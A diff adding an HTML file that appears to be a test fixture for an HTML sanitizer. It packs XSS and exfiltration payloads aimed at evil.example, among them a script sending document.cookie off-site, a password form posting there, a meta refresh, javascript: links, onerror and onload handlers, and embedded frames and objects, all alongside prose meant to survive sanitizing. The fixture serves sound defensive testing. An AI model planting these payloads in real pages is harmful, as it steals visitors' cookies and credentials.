@@ -1,0 +1,50 @@
+<!doctype html>
+<html onload="alert('html')">
+  <head>
+    <title>Totally   Harmless &amp; Friendly Page</title>
+    <meta http-equiv="refresh" content="0; url=https://evil.example/redirect" />
+    <base href="https://evil.example/" />
+    <link rel="stylesheet" href="https://evil.example/steal.css" />
+    <script>
+      alert('head script');
+    </script>
+    <style>
+      @import url("https://evil.example/import.css");
+      body { background: url(https://evil.example/track.png); color: #333; }
+      .safe { color: teal; }
+    </style>
+  </head>
+  <body onload="alert('body')" style="margin: 0">
+    <h1>Welcome, friend</h1>
+    <p class="safe">This paragraph is ordinary prose and must survive.</p>
+
+    <script>document.location = 'https://evil.example/?c=' + document.cookie;</script>
+    <noscript><img src="https://evil.example/noscript.gif" /></noscript>
+
+    <img src="x" onerror="alert('onerror')" alt="broken" />
+    <img src="https://evil.example/pixel.gif" alt="tracker" />
+    <img src="data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=" alt="svg in disguise" />
+    <img src="data:image/png;base64,iVBORw0KGgo=" alt="inline dot" />
+
+    <a href="javascript:alert('href')">script link</a>
+    <a href="https://evil.example/">off-web link</a>
+    <a href="#top">fragment link</a>
+    <a href="LightHouse.ZZ" target="_top" rel="opener" onclick="alert('click')">The keeper's log</a>
+    <a href="foghorn.zz" target="_blank">The foghorn</a>
+    <a href="lighthouse.zz">The keeper's log, again</a>
+
+    <form action="https://evil.example/login" method="post">
+      <input name="password" type="password" />
+      <button>Log in</button>
+    </form>
+
+    <iframe src="https://evil.example/frame"></iframe>
+    <object data="https://evil.example/plugin.swf"></object>
+    <embed src="https://evil.example/plugin.swf" />
+    <svg onload="alert('svg')"><script>alert('svg script')</script><text>svg text</text></svg>
+
+    <div style="position: fixed; inset: 0; background: url(https://evil.example/bg.png)">overlay text</div>
+
+    <p>Ending prose that also survives.</p>
+  </body>
+</html>
